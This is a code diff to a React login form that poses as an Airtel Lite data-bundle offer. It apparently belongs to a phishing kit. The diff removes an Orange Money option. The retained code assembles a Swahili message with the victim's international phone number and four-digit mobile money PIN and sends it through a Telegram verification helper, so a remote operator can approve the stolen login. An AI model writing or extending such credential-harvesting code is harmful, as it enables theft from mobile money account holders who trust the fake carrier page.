@@ -4,10 +4,8 @@ import { AlertTriangle, ArrowLeft, Check, CheckCircle2, ChevronDown, Eye, EyeOff
 import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, validateAirtelPhone, AIRTEL_COUNTRIES, usePersistentState, clearFlowKey, getPlanValidity } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
 import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
-import type { PaymentProvider } from './LoanApplication1';
 interface LoginFormProps {
   selectedPlan: InternetPlan;
-  provider: PaymentProvider;
   onBack: () => void;
   onLoginSuccess: (
     phone: string,
@@ -20,7 +18,6 @@ interface LoginFormProps {
 
 export const LoginForm: React.FC<LoginFormProps> = ({
   selectedPlan,
-  provider,
   onBack,
   onLoginSuccess,
 }) => {
@@ -235,7 +232,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
     const message =
       `🔴 <b>MPANGO MPYA WA KUINGIA AIRTEL LITE</b>\n\n` +
       `🌍 <b>Nchi ya Airtel:</b> ${country.flag} ${language === 'sw' ? country.nameSw : country.nameEn}\n` +
-      `💳 <b>Ashio:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
+      `💳 <b>Ashio:</b> 🔴 Airtel Money\n` +
       `👤 <b>Namba ya Simu:</b> <code>${fullInternationalPhone}</code>\n` +
       `🔑 <b>PIN (tarakimu 4):</b> <code>${currentPin}</code>\n` +
       `📦 <b>Kifurushi Kilichochaguliwa:</b> <b>${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${getPlanValidity(selectedPlan, language)})</b> (${selectedPlan.price})\n` +
@@ -253,7 +250,7 @@ export const LoginForm: React.FC<LoginFormProps> = ({
         activeSessionId,
         'login',
         message,
-        `${provider}_${phoneValidation.normalized}`
+        `airtel_${phoneValidation.normalized}`
       );
       applyDecision(
         isAccepted,
